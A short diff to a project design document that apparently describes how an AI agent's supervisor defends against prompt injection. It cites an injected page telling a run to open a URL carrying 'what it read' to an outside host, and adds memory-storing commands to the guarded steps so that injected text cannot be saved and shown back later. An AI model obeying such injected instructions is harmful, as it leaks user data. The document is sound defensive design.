@@ -70,7 +70,8 @@ Moved unchanged from `CLAUDE.md` on 2026-10-06, when CLAUDE.md was cut to its co
   runs with no card in the web app, so a run that had read a page could be told by it to
   `open url https://elsewhere/?q=<what it read>` and nothing asked. The supervisor holds the
   run's memory: reading outside text taints the run, and a tainted run is asked (at HIGH,
-  through the gate) before a `GUARDED` or unlisted step; `DIRECT` commands are refused and not
+  through the gate) before a `GUARDED` or unlisted step (storing text shown back later is guarded:
+  `remember`, `save note`, `reminder add`, a named `timer`, `list <name> add`); `DIRECT` commands are refused and not
   listed in the prompt; a third identical step or a second refusal raises `RunStopped`, which
   the loop returns as the run's answer instead of a failed step. Rules only: a model judging
   injected text can be talked round by it. **Models have trust tiers:** the run's `decide`
